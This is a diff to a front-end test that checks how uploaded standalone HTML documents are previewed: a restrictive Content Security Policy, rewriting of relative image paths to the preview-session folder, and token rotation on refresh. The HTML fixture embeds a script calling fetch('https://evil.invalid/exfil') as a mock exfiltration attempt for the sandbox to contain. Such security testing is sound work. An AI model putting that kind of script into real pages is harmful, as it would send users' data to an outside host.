@@ -204,22 +204,22 @@ describe("Document Version media preview", () => {
     },
   );
 
-  it("forwards documentId and versionId to HtmlArtifactWorkbench for CSP srcDoc instrumentation and viewport persistence", async () => {
+  it("forwards documentId and versionId to HtmlArtifactWorkbench for CSP srcDoc instrumentation, folder resource rewriting, and viewport persistence", async () => {
     clearHtmlViewportPreferences();
     const { runtime } = await mediaDocument("standalone-html-csp");
     const htmlPayload =
-      '<!doctype html><html><head><title>Standalone</title></head><body><main>Standalone HTML</main><script>fetch("https://evil.invalid/exfil");</script></body></html>';
+      '<!doctype html><html><head><title>Standalone</title></head><body><main>Standalone HTML<img alt="Logo" src="./logo.png"></main><script>fetch("https://evil.invalid/exfil");</script></body></html>';
     const document = await seedRoomUpload(runtime, "standalone-html-upload", {
       file: new File([htmlPayload], "standalone.html", { type: "text/html" }),
       representationFormat: "html",
     });
+    let sessionSeq = 0;
     runtime.server.on(
       "POST",
       "/v0/document-versions/{documentVersionId}/preview-sessions",
       () => ({
         expires_at: "2026-09-07T12:00:00Z",
-        preview_url:
-          "https://preview.example.test/v0/document-previews/standalone-tok/standalone.html",
+        preview_url: `http://127.0.0.1:8089/v0/document-previews/standalone-tok-${++sessionSeq}/standalone.html`,
       }),
     );
 
@@ -247,7 +247,13 @@ describe("Document Version media preview", () => {
       expect(srcDoc).toContain("frame-src 'none'");
       expect(srcDoc).toContain("object-src 'none'");
       expect(srcDoc).toContain("form-action 'none'");
-      expect(srcDoc).toContain("<main>Standalone HTML</main>");
+      expect(srcDoc).toContain(
+        "img-src http://127.0.0.1:8089/v0/document-previews/standalone-tok-1/ data: blob: https:",
+      );
+      expect(srcDoc).toContain(
+        'src="http://127.0.0.1:8089/v0/document-previews/standalone-tok-1/logo.png"',
+      );
+      expect(srcDoc).toContain("<main>Standalone HTML");
       expect(srcDoc).toContain('type:"bridge-init"');
     });
     expect(frame).toHaveAttribute("sandbox", "allow-scripts");
@@ -263,6 +269,22 @@ describe("Document Version media preview", () => {
     expect(readHtmlViewportPreset(undefined, document.id)).toBe("tablet");
     fireEvent.click(screen.getByTestId("html-workbench-mode-annotate"));
     expect(screen.queryByTestId("html-workbench-fallback-overlay")).toBeNull();
+
+    // Expired preview session refresh rotates the session token in srcDoc cleanly.
+    const refreshBtn = await screen.findByRole("button", {
+      name: "Refresh preview",
+    });
+    fireEvent.click(refreshBtn);
+    await waitFor(() => {
+      const refreshedFrame = screen.getByTitle("Preview standalone.html");
+      const refreshedSrcDoc = refreshedFrame.getAttribute("srcdoc") ?? "";
+      expect(refreshedSrcDoc).toContain(
+        "img-src http://127.0.0.1:8089/v0/document-previews/standalone-tok-2/ data: blob: https:",
+      );
+      expect(refreshedSrcDoc).toContain(
+        'src="http://127.0.0.1:8089/v0/document-previews/standalone-tok-2/logo.png"',
+      );
+    });
 
     view.unmount();
     clearHtmlViewportPreferences();
